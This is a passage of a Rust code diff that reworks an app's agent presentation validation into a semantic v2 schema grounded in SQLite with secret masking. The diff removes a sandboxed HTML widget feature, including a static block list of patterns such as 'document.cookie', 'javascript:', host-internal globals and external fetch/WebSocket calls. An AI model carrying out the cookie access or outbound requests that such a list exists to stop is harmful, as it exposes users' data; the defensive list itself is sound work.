@@ -1,42 +1,50 @@
-//! Dual-track Agent rich presentation validation, SQLite grounding and
-//! sandboxed widget sanitization (`ui_present` + `ui_render_widget`).
+//! Semantic agent presentation validation and SQLite grounding (`ui_present`).
 //!
-//! Track A (`ui_present`) validates structured declarative blocks and hydrates
-//! every referenced `item_id` directly from SQLite in a single read snapshot,
-//! automatically dropping hallucinated or soft-deleted items and never exposing
-//! password plaintext.
-//!
-//! Track B (`ui_render_widget`) enforces strict size limits (64 KiB), static
-//! security checks (no `<base>`, meta refresh, external script/stylesheet URLs,
-//! `javascript:` URIs or host globals), and scopes the widget strictly to a
-//! verified `allowedItemIds` subset.
+//! The agent supplies semantic content, verified references and lightweight
+//! display preferences (`auto`, `cards`/`card`, `text`, `media`, `compare`,
+//! `timeline`); the core grounds all `item_id`s and `folder_entry_id`s against
+//! SQLite, masks secret plaintext, and lets the desktop application decide the
+//! concrete layout by surface (`main` vs `quick-search`), item types and counts.
 
 use std::collections::{BTreeSet, HashMap};
 use std::sync::Arc;
 
 use chrono::SecondsFormat;
 use iw_agent::PresentationPort;
+use iw_domain::enums::{ItemType, SecurityLevel, SourceKind};
 use iw_domain::ids::ItemId;
 use iw_domain::models::JsonMap;
 use iw_domain::{IwError, Result};
 use iw_storage::db::Db;
+use iw_storage::folders::{
+    self, FolderEntryKind, FolderEntryQuery, FolderEntryRecord, FolderEntrySort, FolderSampleStatus,
+};
 use iw_storage::{repositories, vault};
 use serde_json::{json, Value};
-use uuid::Uuid;
 
 use crate::asset_preview::{
-    best_asset_preview, model_summary_from_snapshot, snapshot_preview_from_row,
+    best_asset_preview, model_summary_from_snapshot, safe_source_label, snapshot_preview_from_row,
 };
+use crate::folder::folder_card_summary_from_snapshot;
 
-pub const MAX_BLOCKS_PER_PRESENTATION: usize = 12;
-pub const MAX_ITEMS_PER_BLOCK: usize = 24;
-pub const MAX_TABLE_COLUMNS: usize = 8;
-pub const MAX_TABLE_ROWS: usize = 30;
-pub const MAX_GRAPH_NODES: usize = 30;
-pub const MAX_GRAPH_EDGES: usize = 60;
-pub const MAX_WIDGET_TOTAL_BYTES: usize = 64 * 1024;
-pub const MIN_WIDGET_HEIGHT: u64 = 120;
-pub const MAX_WIDGET_HEIGHT: u64 = 900;
+pub const MAX_SECTIONS_PER_PRESENTATION: usize = 12;
+pub const MAX_ITEMS_PER_SECTION: usize = 20;
+pub const MAX_EXPANDED_FOLDER_ENTRIES: usize = 6;
+pub const MAX_FOLLOWUPS: usize = 6;
+
+const LAYOUT_HINTS: [&str; 6] = ["auto", "cards", "text", "media", "compare", "timeline"];
+const ITEM_DISPLAY_HINTS: [&str; 5] = ["auto", "card", "text", "media", "compact"];
+const SECTION_KINDS: [&str; 9] = [
+    "summary",
+    "highlights",
+    "cards",
+    "text_list",
+    "media",
+    "compare",
+    "timeline",
+    "relations",
+    "followups",
+];
 
 /// Desktop presentation port backed by the embedded SQLite database.
 pub(crate) struct CorePresentationPort {
@@ -51,24 +59,15 @@ impl CorePresentationPort {
 }
 
 impl crate::core::IwCore {
-    /// Validate and ground a Track A declarative presentation against this core's database.
+    /// Validate and ground a semantic presentation payload against this core's database.
     pub fn validate_presentation(&self, arguments: &JsonMap) -> Result<Value> {
         validate_declarative_presentation(self.db(), arguments)
-    }
-
-    /// Validate, statically sanitize and scope a Track B sandboxed HTML widget.
-    pub fn validate_widget(&self, arguments: &JsonMap) -> Result<Value> {
-        validate_sandboxed_widget(self.db(), arguments)
     }
 }
 
 impl PresentationPort for CorePresentationPort {
     fn validate_presentation(&self, arguments: &JsonMap) -> Result<Value> {
         validate_declarative_presentation(&self.db, arguments)
-    }
-
-    fn validate_widget(&self, arguments: &JsonMap) -> Result<Value> {
-        validate_sandboxed_widget(&self.db, arguments)
     }
 }
 
@@ -106,26 +105,32 @@ pub(crate) fn hydrate_verified_items(
         for item in items {
             let id = item.id();
             let id_str = id.to_string();
-            let source_kind = sources_map
-                .get(&id)
-                .and_then(|sources| sources.first())
+            let sources = sources_map.get(&id).map(Vec::as_slice).unwrap_or(&[]);
+            let source_kind = sources
+                .first()
                 .map_or("text", |source| source.kind().as_str());
-            let source_location = sources_map
-                .get(&id)
-                .and_then(|sources| sources.first())
-                .and_then(|source| {
-                    if source.kind() == iw_domain::enums::SourceKind::Url {
-                        Some(source.uri().to_owned())
-                    } else {
-                        None
-                    }
-                });
-            let asset_preview = assets_map
-                .get(&id)
-                .and_then(|assets| best_asset_preview(assets));
+            let source_url = sources.first().and_then(|source| {
+                if source.kind() == SourceKind::Url {
+                    Some(source.uri().to_owned())
+                } else {
+                    None
+                }
+            });
+            let source_location = safe_source_label(&item, sources);
+            let assets = assets_map.get(&id).map(Vec::as_slice).unwrap_or(&[]);
+            let asset_preview = best_asset_preview(assets);
             let snapshot_preview = item_snaps.get(&id).map(snapshot_preview_from_row);
             let model_summary = item_snaps.get(&id).and_then(model_summary_from_snapshot);
             let has_secret = secret_ids.contains(&id);
+            let folder_summary = if item.primary_type() == ItemType::Folder
+                && !has_secret
+                && item.security_level() != SecurityLevel::Secret
+            {
+                folders::latest_snapshot_for_item(conn, id)?
+                    .map(|snap| folder_card_summary_from_snapshot(&snap, item.summary()))
+            } else {
+                None
+            };
 
             hydrated.insert(
                 id_str.clone(),
@@ -137,7 +142,8 @@ pub(crate) fn hydrate_verified_items(
                     "category": item.category(),
                     "tags": item.tags(),
                     "sourceKind": source_kind,
-                    "sourceUrl": source_location,
+                    "sourceLocation": source_location,
+                    "sourceUrl": source_url,
                     "hasSecret": has_secret,
                     "cloudPolicy": item.cloud_policy().as_str(),
                     "securityLevel": item.security_level().as_str(),
@@ -145,6 +151,7 @@ pub(crate) fn hydrate_verified_items(
                     "assetPreview": asset_preview,
                     "snapshotPreview": snapshot_preview,
                     "modelSummary": model_summary,
+                    "folderSummary": folder_summary,
                 }),
             );
         }
@@ -152,252 +159,431 @@ pub(crate) fn hydrate_verified_items(
     })
 }
 
-/// Validate and hydrate a Track A declarative `AgentPresentation`.
+type HydratedFolderEntries = (HashMap<String, Value>, HashMap<String, Vec<String>>);
+
+/// Hydrate verified folder entry references (`folder_entry_ids` + `expand_children`)
+/// bounded to real, non-secret folder entries belonging to verified `item_id`s.
+fn hydrate_verified_folder_entries(
+    db: &Db,
+    verified_items: &HashMap<String, Value>,
+    requested_entries: &[(String, String)],
+    expand_parent_ids: &[String],
+) -> Result<HydratedFolderEntries> {
+    let mut entries_by_id: HashMap<String, Value> = HashMap::new();
+    let mut expanded_by_parent: HashMap<String, Vec<String>> = HashMap::new();
+    if requested_entries.is_empty() && expand_parent_ids.is_empty() {
+        return Ok((entries_by_id, expanded_by_parent));
+    }
+
+    db.snapshot(|conn| {
+        for (parent_item_id, raw_entry_id) in requested_entries {
+            let Some(item_meta) = verified_items.get(parent_item_id) else {
+                continue;
+            };
+            if is_secret_verified(item_meta) {
+                continue;
+            }
+            let Ok(entry_uuid) = uuid::Uuid::parse_str(raw_entry_id.trim()) else {
+                continue;
+            };
+            let canonical_eid = entry_uuid.hyphenated().to_string();
+            let Some(record) = folders::get_entry_by_id(conn, &canonical_eid)? else {
+                continue;
+            };
+            if record.item_id.to_string() != *parent_item_id {
+                continue;
+            }
+            entries_by_id.insert(canonical_eid, folder_entry_json(parent_item_id, &record));
+        }
+
+        let mut seen_parents = BTreeSet::new();
+        for parent_id in expand_parent_ids {
+            if !seen_parents.insert(parent_id.clone()) {
+                continue;
+            }
+            let Some(item_meta) = verified_items.get(parent_id) else {
+                continue;
+            };
+            if is_secret_verified(item_meta)
+                || item_meta.get("primaryType").and_then(Value::as_str) != Some("folder")
+            {
+                continue;
+            }
+            let Ok(parsed_id) = ItemId::parse(parent_id, "item_id") else {
+                continue;
+            };
+            let Some(snap) = folders::latest_snapshot_for_item(conn, parsed_id)? else {
+                continue;
+            };
+            let page = folders::list_entries(
+                conn,
+                &snap.id,
+                &FolderEntryQuery {
+                    parent_path: None,
+                    search: None,
+                    format_family: None,
+                    entry_kind: Some(FolderEntryKind::File),
+                    sort: FolderEntrySort::Importance,
+                    limit: MAX_EXPANDED_FOLDER_ENTRIES as u32,
+                    offset: 0,
+                },
+            )?;
+            let mut ids_for_parent = Vec::new();
+            for record in page.entries {
+                if record.sample_status == FolderSampleStatus::SkippedSecret {
+                    continue;
+                }
+                let eid = record.id.clone();
+                entries_by_id
+                    .entry(eid.clone())
+                    .or_insert_with(|| folder_entry_json(parent_id, &record));
+                ids_for_parent.push(eid);
+            }
+            if !ids_for_parent.is_empty() {
+                expanded_by_parent.insert(parent_id.clone(), ids_for_parent);
+            }
+        }
+        Ok((entries_by_id, expanded_by_parent))
+    })
+}
+
+fn is_secret_verified(meta: &Value) -> bool {
+    meta.get("hasSecret").and_then(Value::as_bool) == Some(true)
+        || meta.get("securityLevel").and_then(Value::as_str) == Some("secret")
+}
+
+fn folder_entry_json(parent_item_id: &str, record: &FolderEntryRecord) -> Value {
+    let is_secret_entry = record.sample_status == FolderSampleStatus::SkippedSecret;
+    let kind = if record.entry_kind == FolderEntryKind::Dir {
+        "directory"
+    } else {
+        record.format_family.as_str()
+    };
+    let has_preview = !is_secret_entry
+        && matches!(
+            record
+                .extension
+                .as_deref()
+                .map(str::to_ascii_lowercase)
+                .as_deref(),
+            Some("png" | "jpg" | "jpeg" | "webp" | "gif" | "bmp")
+        );
+    let excerpt = if is_secret_entry {
+        None
+    } else {
+        record
+            .excerpt
+            .as_deref()
+            .map(|text| clip_str(text, 160))
+            .filter(|s| !s.is_empty())
+    };
+    json!({
+        "entryId": record.id,
+        "itemId": parent_item_id,
+        "path": record.relative_path,
+        "name": record.name,
+        "kind": kind,
+        "extension": record.extension,
+        "sizeBytes": record.size_bytes,
+        "excerpt": excerpt,
+        "hasPreview": has_preview,
+    })
+}
+
+/// Validate and hydrate a semantic `AgentPresentation` (schema v2).
+///
+/// Accepts semantic v2 payloads (`title`, `summary`, `layout_hint`/`layoutHint`,
+/// `items`, `sections`, `followups`) as well as legacy v1 `blocks` payloads,
+/// dropping any historical `widget_slot` blocks and hallucinated ids.
 pub fn validate_declarative_presentation(db: &Db, arguments: &JsonMap) -> Result<Value> {
     let title = optional_clipped(arguments.get("title"), 200);
-    let subtitle = optional_clipped(arguments.get("subtitle"), 400);
-    let layout = match arguments.get("layout").and_then(Value::as_str) {
-        Some("grid") => "grid",
-        Some("split") => "split",
-        Some("stack") | None => "stack",
-        Some(_) => {
+    let summary = optional_clipped(
+        arguments
+            .get("summary")
+            .or_else(|| arguments.get("subtitle")),
+        1_000,
+    );
+    let layout_hint = parse_layout_hint(
+        arguments
+            .get("layout_hint")
+            .or_else(|| arguments.get("layoutHint"))
+            .or_else(|| arguments.get("layout")),
+    )?;
+
+    let mut raw_sections: Vec<Value> = Vec::new();
+    let mut top_followups: Vec<Value> = Vec::new();
+
+    if let Some(sections) = arguments.get("sections").and_then(Value::as_array) {
+        if sections.len() > MAX_SECTIONS_PER_PRESENTATION {
             return Err(IwError::validation(
-                "layout",
-                "layout must be one of: stack, grid, split",
+                "sections",
+                format!("sections must contain at most {MAX_SECTIONS_PER_PRESENTATION} items"),
             ));
         }
-    };
-    let raw_blocks = arguments
-        .get("blocks")
-        .and_then(Value::as_array)
-        .ok_or_else(|| IwError::validation("blocks", "blocks must be a non-empty array"))?;
-    if raw_blocks.is_empty() || raw_blocks.len() > MAX_BLOCKS_PER_PRESENTATION {
-        return Err(IwError::validation(
-            "blocks",
-            format!("blocks must contain between 1 and {MAX_BLOCKS_PER_PRESENTATION} items"),
-        ));
-    }
-
-    // Collect every candidate item id across all blocks for one batched snapshot read.
-    let mut candidate_ids = Vec::new();
-    for block in raw_blocks {
-        collect_item_ids_from_block(block, &mut candidate_ids);
-    }
-    let verified = hydrate_verified_items(db, &candidate_ids)?;
-
-    let mut clean_blocks = Vec::with_capacity(raw_blocks.len());
-    for raw_block in raw_blocks {
-        if let Some(block) = sanitize_block(raw_block, &verified)? {
-            clean_blocks.push(block);
+        raw_sections.extend(sections.iter().cloned());
+    } else if let Some(blocks) = arguments.get("blocks").and_then(Value::as_array) {
+        if blocks.len() > MAX_SECTIONS_PER_PRESENTATION {
+            return Err(IwError::validation(
+                "blocks",
+                format!("blocks must contain at most {MAX_SECTIONS_PER_PRESENTATION} items"),
+            ));
+        }
+        for block in blocks {
+            if block.get("type").and_then(Value::as_str) == Some("followup_queries") {
+                if let Some(queries) = block.get("queries").and_then(Value::as_array) {
+                    top_followups.extend(queries.iter().cloned());
+                }
+                continue;
+            }
+            if let Some(converted) = convert_v1_block_to_section(block) {
+                raw_sections.push(converted);
+            }
         }
     }
-    if clean_blocks.is_empty() {
+
+    if raw_sections.is_empty() {
+        if let Some(items) = arguments.get("items").and_then(Value::as_array) {
+            if !items.is_empty() {
+                raw_sections.push(json!({
+                    "kind": if layout_hint == "media" { "media" } else if layout_hint == "text" { "text_list" } else { "cards" },
+                    "displayHint": normalize_item_display_hint(Some(&Value::String(layout_hint.clone()))),
+                    "items": items,
+                }));
+            }
+        }
+    }
+
+    if let Some(followups) = arguments.get("followups").and_then(Value::as_array) {
+        top_followups.extend(followups.iter().cloned());
+    }
+
+    // Collect every candidate item id across top-level shortcut items + sections.
+    let mut candidate_ids = Vec::new();
+    for section in &raw_sections {
+        collect_item_ids_from_section(section, &mut candidate_ids);
+    }
+    if candidate_ids.is_empty() && raw_sections.is_empty() && summary.is_none() {
         return Err(IwError::validation(
-            "blocks",
-            "presentation contained no valid blocks after verification",
+            "sections",
+            "presentation must provide summary, items, or sections",
         ));
     }
 
-    let mut out = serde_json::Map::new();
-    out.insert("schemaVersion".to_owned(), json!(1));
+    let verified = hydrate_verified_items(db, &candidate_ids)?;
+    let (requested_entries, expand_parents) = collect_folder_requests(&raw_sections, &verified);
+    let (folder_entries_by_id, expanded_by_parent) =
+        hydrate_verified_folder_entries(db, &verified, &requested_entries, &expand_parents)?;
+
+    let mut clean_sections = Vec::with_capacity(raw_sections.len() + 1);
+    for (index, raw_section) in raw_sections.iter().enumerate() {
+        if let Some(section) = sanitize_section(
+            raw_section,
+            index,
+            &verified,
+            &folder_entries_by_id,
+            &expanded_by_parent,
+        )? {
+            clean_sections.push(section);
+        }
+    }
+
+    let clean_followups = sanitize_followups(&top_followups);
+    if clean_sections.is_empty() && summary.is_none() && clean_followups.is_empty() {
+        return Err(IwError::validation(
+            "sections",
+            "presentation contained no valid sections or items after verification",
+        ));
+    }
+
+    let items_by_id: JsonMap = verified.into_iter().collect();
+    let entries_map: JsonMap = folder_entries_by_id.into_iter().collect();
+
+    let mut out = JsonMap::new();
+    out.insert("schemaVersion".to_owned(), json!(2));
     if let Some(title) = title {
         out.insert("title".to_owned(), Value::String(title));
     }
-    if let Some(subtitle) = subtitle {
-        out.insert("subtitle".to_owned(), Value::String(subtitle));
+    if let Some(summary) = summary {
+        out.insert("summary".to_owned(), Value::String(summary));
     }
-    out.insert("layout".to_owned(), Value::String(layout.to_owned()));
-    out.insert("blocks".to_owned(), Value::Array(clean_blocks));
+    out.insert("layoutHint".to_owned(), Value::String(layout_hint));
+    out.insert("sections".to_owned(), Value::Array(clean_sections));
+    if !clean_followups.is_empty() {
+        out.insert("followups".to_owned(), Value::Array(clean_followups));
+    }
+    out.insert("itemsById".to_owned(), Value::Object(items_by_id));
+    if !entries_map.is_empty() {
+        out.insert("folderEntriesById".to_owned(), Value::Object(entries_map));
+    }
     Ok(Value::Object(out))
 }
 
-/// Validate, statically sanitize, and scope a Track B sandboxed HTML/CSS/JS widget.
-pub fn validate_sandboxed_widget(db: &Db, arguments: &JsonMap) -> Result<Value> {
-    let title = required_clipped(arguments.get("title"), "title", 160)?;
-    let summary = required_clipped(arguments.get("summary"), "summary", 400)?;
-    let html = arguments
-        .get("html")
-        .and_then(Value::as_str)
-        .map(str::trim)
-        .filter(|value| !value.is_empty())
-        .ok_or_else(|| IwError::validation("html", "html must not be empty"))?;
-    let css = arguments
-        .get("css")
-        .and_then(Value::as_str)
-        .unwrap_or_default();
-    let js = arguments
-        .get("js")
-        .and_then(Value::as_str)
-        .unwrap_or_default();
-
-    let total_bytes = html.len() + css.len() + js.len();
-    if total_bytes > MAX_WIDGET_TOTAL_BYTES {
-        return Err(IwError::validation(
-            "widget",
-            format!("widget code exceeds the {MAX_WIDGET_TOTAL_BYTES}-byte limit"),
-        ));
-    }
-
-    check_widget_static_safety(html, css, js)?;
-
-    let height = arguments
-        .get("height")
-        .and_then(Value::as_u64)
-        .unwrap_or(360)
-        .clamp(MIN_WIDGET_HEIGHT, MAX_WIDGET_HEIGHT);
-
-    let raw_item_ids: Vec<String> = arguments
-        .get("item_ids")
-        .or_else(|| arguments.get("itemIds"))
-        .and_then(Value::as_array)
-        .map(|items| {
-            items
-                .iter()
-                .filter_map(Value::as_str)
-                .take(MAX_ITEMS_PER_BLOCK)
-                .map(str::to_owned)
-                .collect()
-        })
-        .unwrap_or_default();
-
-    let verified = hydrate_verified_items(db, &raw_item_ids)?;
-    let mut allowed_item_ids = Vec::new();
-    let mut allowed_items = Vec::new();
-    for raw in &raw_item_ids {
-        if let Ok(id) = ItemId::parse(raw, "item_id") {
-            let key = id.to_string();
-            if let Some(item) = verified.get(&key) {
-                if !allowed_item_ids.contains(&key) {
-                    allowed_item_ids.push(key);
-                    allowed_items.push(item.clone());
-                }
-            }
-        }
-    }
-
-    let widget_id = Uuid::now_v7().to_string();
-    Ok(json!({
-        "schemaVersion": 1,
-        "title": title,
-        "layout": "stack",
-        "blocks": [{
-            "type": "widget_slot",
-            "widgetId": widget_id,
-            "title": title,
-            "summary": summary,
-            "runtime": "sandbox_html_v1",
-            "payload": {
-                "widgetId": widget_id,
-                "title": title,
-                "summary": summary,
-                "html": html,
-                "css": css,
-                "js": js,
-                "height": height,
-                "allowedItemIds": allowed_item_ids,
-                "allowedItems": allowed_items,
-            }
-        }]
-    }))
+/// Grounded fallback item ids, snippets, and folder child entry ids harvested
+/// from tool outputs when the model finishes without calling `ui_present`.
+#[derive(Debug, Default, Clone)]
+pub(crate) struct FallbackEvidence {
+    pub(crate) item_ids: Vec<String>,
+    pub(crate) snippets: HashMap<String, String>,
+    pub(crate) folder_entry_ids: HashMap<String, Vec<String>>,
 }
 
-/// Static pre-flight guard for Track B sandboxed widgets.
-///
-/// The iframe itself already enforces `sandbox="allow-scripts"` (opaque null
-/// origin) and `default-src 'none'; connect-src 'none'`; this static pass adds
-/// defense in depth before persisting or delivering code to the frontend.
-pub fn check_widget_static_safety(html: &str, css: &str, js: &str) -> Result<()> {
-    let combined_lower = format!("{html}\n{css}\n{js}").to_ascii_lowercase();
-    let forbidden_patterns: &[(&str, &str)] = &[
-        ("<base", "widget must not declare a <base> tag"),
-        ("http-equiv=\"refresh\"", "widget must not use meta refresh"),
-        ("http-equiv='refresh'", "widget must not use meta refresh"),
-        (
-            "__tauri_internals__",
-            "widget must not reference host internals",
-        ),
-        ("__tauri__", "widget must not reference host internals"),
-        ("javascript:", "widget must not use javascript: URLs"),
-        ("document.cookie", "widget must not access cookies"),
-        ("window.top", "widget must not access window.top"),
-        ("window.open(", "widget must not open external popups"),
-    ];
-    for (pattern, reason) in forbidden_patterns {
-        if combined_lower.contains(pattern) {
-            return Err(IwError::validation("widget", *reason));
-        }
-    }
-    // Reject external script/stylesheet/iframe/fetch URLs statically.
-    let external_tag_patterns = [
-        "<script src=\"http",
-        "<script src='http",
-        "<link href=\"http",
-        "<link href='http",
-        "<iframe",
-        "fetch(\"http",
-        "fetch('http",
-        "xmlhttprequest",
-        "websocket(",
-    ];
-    for pattern in external_tag_patterns {
-        if combined_lower.contains(pattern) {
-            return Err(IwError::validation(
-                "widget",
-                "widget must be strictly offline with no external network requests or nested frames",
-            ));
-        }
-    }
-    Ok(())
-}
-
-/// Synthesize a grounded Track A `AgentPresentation` when a run produced
-/// citations (or deterministic answer) without calling `ui_present`.
+/// Deterministic fallback when a run produces answers with grounded citations or
+/// retrieved tool evidence (or deterministic mode) without calling `ui_present`.
 pub(crate) fn build_fallback_presentation(
     db: &Db,
     query: &str,
     citations: &[JsonMap],
+    evidence: &FallbackEvidence,
     live_hit_ids: &[String],
 ) -> Option<Value> {
-    if citations.is_empty() {
-        return None;
-    }
-    let live_set: BTreeSet<&str> = live_hit_ids.iter().map(String::as_str).collect();
+    const MAX_FALLBACK_ITEMS: usize = 8;
+
     let mut item_ids = Vec::new();
+    let mut seen_items = BTreeSet::new();
     let mut snippets: HashMap<String, String> = HashMap::new();
+    let mut push_item = |raw_id: &str, raw_snippet: Option<&str>| {
+        let Ok(parsed) = ItemId::parse(raw_id, "item_id") else {
+            return;
+        };
+        let canonical = parsed.to_string();
+        if seen_items.insert(canonical.clone()) {
+            if item_ids.len() >= MAX_FALLBACK_ITEMS {
+                return;
+            }
+            item_ids.push(canonical.clone());
+        }
+        if let Some(text) = raw_snippet {
+            let trimmed: String = text.trim().chars().take(220).collect();
+            if !trimmed.is_empty() {
+                snippets.entry(canonical).or_insert(trimmed);
+            }
+        }
+    };
+
     for citation in citations {
         if let Some(id) = citation.get("item_id").and_then(Value::as_str) {
-            if !snippets.contains_key(id) {
-                item_ids.push(id.to_owned());
-                let snippet = citation
-                    .get("snippet")
-                    .and_then(Value::as_str)
-                    .unwrap_or_default()
-                    .chars()
-                    .take(220)
-                    .collect();
-                snippets.insert(id.to_owned(), snippet);
+            push_item(id, citation.get("snippet").and_then(Value::as_str));
+        }
+    }
+    for id in &evidence.item_ids {
+        let snippet = evidence.snippets.get(id).map(String::as_str).or_else(|| {
+            ItemId::parse(id, "item_id")
+                .ok()
+                .and_then(|parsed| evidence.snippets.get(&parsed.to_string()))
+                .map(String::as_str)
+        });
+        push_item(id, snippet);
+    }
+    if item_ids.is_empty() {
+        return None;
+    }
+
+    let mut evidence_entries_by_parent: HashMap<String, Vec<String>> = HashMap::new();
+    for (parent_raw, eids) in &evidence.folder_entry_ids {
+        let Ok(parsed) = ItemId::parse(parent_raw, "item_id") else {
+            continue;
+        };
+        let canonical = parsed.to_string();
+        let bucket = evidence_entries_by_parent.entry(canonical).or_default();
+        for eid in eids {
+            if bucket.len() >= MAX_EXPANDED_FOLDER_ENTRIES {
+                break;
+            }
+            if !bucket.contains(eid) {
+                bucket.push(eid.clone());
             }
         }
     }
+
     let verified = hydrate_verified_items(db, &item_ids).ok()?;
+    let live_set: BTreeSet<&str> = live_hit_ids.iter().map(String::as_str).collect();
     let mut cards = Vec::new();
-    let mut new_count = 0usize;
+    let mut explicit_entry_pairs: Vec<(String, String)> = Vec::new();
+    let mut expand_parents = Vec::new();
+    let mut folders_with_explicit = Vec::new();
     for id in &item_ids {
-        if let Some(resolved) = verified.get(id) {
+        if let Some(meta) = verified.get(id) {
             let is_new = !live_set.is_empty() && !live_set.contains(id.as_str());
-            if is_new {
-                new_count += 1;
+            let is_folder = meta.get("primaryType").and_then(Value::as_str) == Some("folder");
+            if is_folder {
+                if let Some(explicit) = evidence_entries_by_parent.get(id).filter(|v| !v.is_empty())
+                {
+                    folders_with_explicit.push(id.clone());
+                    for eid in explicit.iter().take(MAX_EXPANDED_FOLDER_ENTRIES) {
+                        explicit_entry_pairs.push((id.clone(), eid.clone()));
+                    }
+                } else {
+                    expand_parents.push(id.clone());
+                }
+            }
+            let mut highlights = Vec::new();
+            if let Some(snippet) = snippets.get(id).filter(|s| !s.is_empty()) {
+                highlights.push(Value::String(snippet.clone()));
             }
             cards.push(json!({
                 "itemId": id,
-                "badge": if is_new { "Agent 新发现" } else { "关键依据" },
-                "highlight": snippets.get(id).cloned().unwrap_or_default(),
-                "resolved": resolved,
+                "reason": if is_new { "Agent 补充发现的直接依据" } else { "关键命中依据" },
+                "displayHint": "auto",
+                "highlights": highlights,
+                "expandChildren": is_folder,
             }));
         }
     }
     if cards.is_empty() {
         return None;
+    }
+
+    let (mut folder_entries_by_id, mut expanded_by_parent) =
+        hydrate_verified_folder_entries(db, &verified, &explicit_entry_pairs, &expand_parents)
+            .ok()?;
+
+    // If explicit folder entry ids failed verification, fall back to expanding default top entries.
+    let mut fallback_expand = Vec::new();
+    for parent_id in folders_with_explicit {
+        let has_surviving = evidence_entries_by_parent
+            .get(&parent_id)
+            .is_some_and(|eids| {
+                eids.iter()
+                    .any(|eid| folder_entries_by_id.contains_key(eid))
+            });
+        if !has_surviving {
+            fallback_expand.push(parent_id);
+        }
+    }
+    if !fallback_expand.is_empty() {
+        if let Ok((extra_entries, extra_expanded)) =
+            hydrate_verified_folder_entries(db, &verified, &[], &fallback_expand)
+        {
+            folder_entries_by_id.extend(extra_entries);
+            expanded_by_parent.extend(extra_expanded);
+        }
+    }
+
+    for card in &mut cards {
+        if let Some(obj) = card.as_object_mut() {
+            let id = obj.get("itemId").and_then(Value::as_str).unwrap_or("");
+            let mut attached: Vec<String> = evidence_entries_by_parent
+                .get(id)
+                .map(|eids| {
+                    eids.iter()
+                        .filter(|eid| folder_entries_by_id.contains_key(eid.as_str()))
+                        .take(MAX_EXPANDED_FOLDER_ENTRIES)
+                        .cloned()
+                        .collect()
+                })
+                .unwrap_or_default();
+            if attached.is_empty() {
+                if let Some(child_ids) = expanded_by_parent.get(id) {
+                    attached.extend(child_ids.iter().cloned());
+                }
+            }
+            if !attached.is_empty() {
+                obj.insert(
+                    "folderEntryIds".to_owned(),
+                    Value::Array(attached.into_iter().map(Value::String).collect()),
+                );
+            }
+        }
     }
 
     let trimmed = query.trim();
@@ -408,8 +594,8 @@ pub(crate) fn build_fallback_presentation(
             "intent": "expand"
         }),
         json!({
-            "label": "对比异同",
-            "query": format!("对比「{trimmed}」相关的不同记录，列出核心差异与结论"),
+            "label": "对比异同与结论",
+            "query": format!("对比分析「{trimmed}」相关的条目差异并给出结论"),
             "intent": "compare"
         }),
         json!({
@@ -419,493 +605,571 @@ pub(crate) fn build_fallback_presentation(
         }),
     ];
 
-    let mut blocks = Vec::new();
-    if new_count > 0 {
-        blocks.push(json!({
-            "type": "metric_strip",
-            "metrics": [
-                { "label": "推荐依据", "value": format!("{} 条", cards.len()) },
-                { "label": "补充新发现", "value": format!("{new_count} 条"), "hint": "实时检索未直接命中" }
-            ]
-        }));
+    let items_by_id: JsonMap = verified.into_iter().collect();
+    let mut out = JsonMap::new();
+    out.insert("schemaVersion".to_owned(), json!(2));
+    out.insert("layoutHint".to_owned(), Value::String("auto".to_owned()));
+    out.insert(
+        "sections".to_owned(),
+        json!([{
+            "id": "sec-fallback-items",
+            "kind": "cards",
+            "title": "Agent 推荐结果",
+            "displayHint": "auto",
+            "items": cards,
+        }]),
+    );
+    out.insert("followups".to_owned(), Value::Array(followups));
+    out.insert("itemsById".to_owned(), Value::Object(items_by_id));
+    if !folder_entries_by_id.is_empty() {
+        out.insert(
+            "folderEntriesById".to_owned(),
+            Value::Object(folder_entries_by_id.into_iter().collect()),
+        );
     }
-    blocks.push(json!({
-        "type": "item_cards",
-        "heading": "Agent 推荐结果",
-        "display": "list",
-        "items": cards,
-    }));
-    blocks.push(json!({
-        "type": "followup_queries",
-        "heading": "继续探索",
-        "queries": followups,
-    }));
-
-    Some(json!({
-        "schemaVersion": 1,
-        "layout": "stack",
-        "blocks": blocks,
-    }))
+    Some(Value::Object(out))
 }
 
-fn collect_item_ids_from_block(block: &Value, out: &mut Vec<String>) {
-    let Some(map) = block.as_object() else {
+fn parse_layout_hint(raw: Option<&Value>) -> Result<String> {
+    let Some(text) = raw.and_then(Value::as_str) else {
+        return Ok("auto".to_owned());
+    };
+    let cleaned = text.trim().to_ascii_lowercase();
+    match cleaned.as_str() {
+        "" | "auto" | "stack" | "split" => Ok("auto".to_owned()),
+        "cards" | "card" | "grid" => Ok("cards".to_owned()),
+        "list" | "text" => Ok("text".to_owned()),
+        _ if LAYOUT_HINTS.contains(&cleaned.as_str()) => Ok(cleaned),
+        _ => Err(IwError::validation(
+            "layout_hint",
+            "layout_hint must be one of: auto, cards, text, media, compare, timeline",
+        )),
+    }
+}
+
+fn normalize_item_display_hint(raw: Option<&Value>) -> String {
+    let Some(text) = raw.and_then(Value::as_str) else {
+        return "auto".to_owned();
+    };
+    let cleaned = text.trim().to_ascii_lowercase();
+    match cleaned.as_str() {
+        "cards" | "card" => "card".to_owned(),
+        "list" | "text" => "text".to_owned(),
+        "gallery" | "media" => "media".to_owned(),
+        "compact" => "compact".to_owned(),
+        _ if ITEM_DISPLAY_HINTS.contains(&cleaned.as_str()) => cleaned,
+        _ => "auto".to_owned(),
+    }
+}
+
+fn convert_v1_block_to_section(block: &Value) -> Option<Value> {
+    let obj = block.as_object()?;
+    let btype = obj.get("type").and_then(Value::as_str)?.trim();
+    match btype {
+        "widget_slot" => None,
+        "answer_lead" => Some(json!({
+            "kind": "summary",
+            "title": obj.get("heading"),
+            "body": obj.get("summary"),
+            "bullets": obj.get("bullets"),
+            "item_ids": obj.get("citationItemIds"),
+        })),
+        "item_cards" => {
+            let display = obj.get("display").and_then(Value::as_str).unwrap_or("auto");
+            let kind = if display == "list" {
+                "text_list"
+            } else {
+                "cards"
+            };
+            Some(json!({
+                "kind": kind,
+                "title": obj.get("heading"),
+                "displayHint": normalize_item_display_hint(Some(&Value::String(display.to_owned()))),
+                "items": obj.get("items"),
+            }))
+        }
+        "gallery" => Some(json!({
+            "kind": "media",
+            "title": obj.get("heading"),
+            "displayHint": "media",
+            "items": obj.get("items"),
+        })),
+        "comparison_table" => Some(json!({
+            "kind": "compare",
+            "title": obj.get("heading"),
+            "compare_fields": obj.get("columns"),
+            "items": obj.get("rows"),
+        })),
+        "timeline" => Some(json!({
+            "kind": "timeline",
+            "title": obj.get("heading"),
+            "events": obj.get("events"),
+        })),
+        "narrative_cluster" => Some(json!({
+            "kind": "text_list",
+            "title": obj.get("heading"),
